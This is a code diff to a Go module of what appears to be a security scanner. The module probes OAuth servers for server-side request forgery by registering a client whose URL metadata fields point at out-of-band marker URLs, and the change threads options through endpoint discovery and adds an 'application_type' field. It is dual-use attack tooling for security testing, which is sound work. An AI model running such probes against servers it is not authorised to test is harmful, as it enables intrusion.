@@ -39,7 +39,7 @@ func (e *OAuthMetadataSSRFExecutor) Execute(ctx context.Context, target string, 
 	vars := attack.NewVars(target, opts.OOBListenerURL)
 	client := attack.NewHTTPClient(opts, vars)
 
-	registrationEndpoint, err := e.discoverRegistrationEndpoint(ctx, client, vars.BaseURL)
+	registrationEndpoint, err := e.discoverRegistrationEndpoint(ctx, client, vars.BaseURL, opts)
 	if err != nil {
 		return nil, err
 	}
@@ -76,10 +76,11 @@ func (e *OAuthMetadataSSRFExecutor) Execute(ctx context.Context, target string, 
 	// each with a field-specific marker path.
 	clientName := "batesian-ssrf-" + vars.RandID
 	body := map[string]interface{}{
-		"client_name":    clientName,
-		"redirect_uris":  []string{"https://batesian.invalid/callback"},
-		"grant_types":    []string{"authorization_code"},
-		"response_types": []string{"code"},
+		"client_name":      clientName,
+		"application_type": "web",
+		"redirect_uris":    []string{"https://batesian.invalid/callback"},
+		"grant_types":      []string{"authorization_code"},
+		"response_types":   []string{"code"},
 	}
 	markerFor := map[string]string{}
 	for _, field := range urlMetadataFields {
@@ -180,8 +181,8 @@ func privateCallbackDestination(raw string) bool {
 	return ip != nil && (ip.IsPrivate() || ip.IsLoopback() || ip.IsLinkLocalUnicast())
 }
 
-func (e *OAuthMetadataSSRFExecutor) discoverRegistrationEndpoint(ctx context.Context, client *attack.HTTPClient, baseURL string) (string, error) {
-	fields, err := discoverOAuthFields(ctx, client, baseURL, "registration_endpoint")
+func (e *OAuthMetadataSSRFExecutor) discoverRegistrationEndpoint(ctx context.Context, client *attack.HTTPClient, baseURL string, opts attack.Options) (string, error) {
+	fields, err := discoverOAuthFields(ctx, client, baseURL, opts, "registration_endpoint")
 	return fields["registration_endpoint"], err
 }
 
